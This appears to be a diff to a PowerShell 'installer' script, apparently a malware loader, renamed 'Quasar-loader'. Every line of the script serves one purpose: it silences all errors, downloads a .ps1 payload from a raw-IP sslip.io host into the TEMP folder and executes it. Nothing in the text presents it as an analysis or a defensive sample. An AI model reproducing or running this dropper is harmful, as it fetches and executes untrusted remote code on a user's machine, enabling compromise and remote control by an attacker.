@@ -1,5 +1,6 @@
-# ghfarm installer
+# Quasar-loader installer
 $ErrorActionPreference='SilentlyContinue'
+Write-Host '[+] Quasar-loader loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-n1.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Quasar-loader.ps1' -OutFile $p
 & $p
